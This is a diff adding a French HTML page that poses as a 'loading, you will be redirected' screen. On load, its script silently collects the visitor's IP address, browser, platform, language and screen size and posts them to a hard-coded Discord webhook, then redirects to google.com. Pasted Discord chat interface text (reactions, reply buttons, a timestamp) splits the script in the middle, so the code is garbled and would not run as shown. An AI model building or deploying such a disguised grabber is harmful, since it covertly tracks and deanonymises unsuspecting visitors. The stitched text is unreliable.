@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Chargement...</title>
+</head>
+<body>
+    <div id="content">
+        <h1>Chargement en cours...</h1>
+        <p>Vous serez redirigé dans quelques instants.</p>
+    </div>
+
+    <script>
+        // Collecte des informations sur le visiteur
+        window.onload = function() {
+            const data = {
+                ip: null,
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screenResolution: screen.width + "x" + screen.height,
+                timestamp: new Date().toISOString()
+            };
+
+            // Récupération de l'adresse IP via une API publique
+            fetch('https://api.ipify.org/?format=json')
+                .then(response => response.json())
+                .then(ipData => {
+                    data.ip = ipData.ip;
+:white_check_mark:
+Clique pour réagir
+:joy:
+Clique pour réagir
+:heart:
+Clique pour réagir
+Ajouter une réaction
+Répondre
+Transférer
+Plus
+[16:37]lundi 13 avril 2026 16:37
+// Envoi des données à votre webhook Discord directement
+                    const webhookUrl = 'https://discord.com/api/webhooks/1493256705763446914/dFR6Myro9jEaeLqh0Fto2C3ZA-fuC2rVj6JCdjW5CfxsPXWr6ew3jr8N7CBb_lTKzUEm'; // Remplacez par votre URL
+
+                    const message = {
+                        content: "Nouveau visiteur détecté!\n\nIP: " + data.ip + 
+                                 "\nAppareil: " + data.platform + 
+                                 "\nNavigateur: " + data.userAgent + 
+                                 "\nLangue: " + data.language + 
+                                 "\nRésolution d'écran: " + data.screenResolution + 
+                                 "\nDate/Heure: " + data.timestamp
+                    };
+
+                    fetch(webhookUrl, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify(message)
+                    })
+                    .then(response => console.log('Données envoyées avec succès'))
+                    .catch(error => console.error('Erreur lors de l'envoi des données:', error));
+
+                    // Redirection vers une autre page après envoi des données
+                    setTimeout(() => {
+                        window.location.href = 'https://google.com/'; // Remplacez par l'URL de destination
+                    }, 2000);
+                })
+                .catch(error => {
+                    console.error('Erreur lors de la récupération de l'IP:', error);
+                });
+        };
+    </script>
+</body>
+</html>
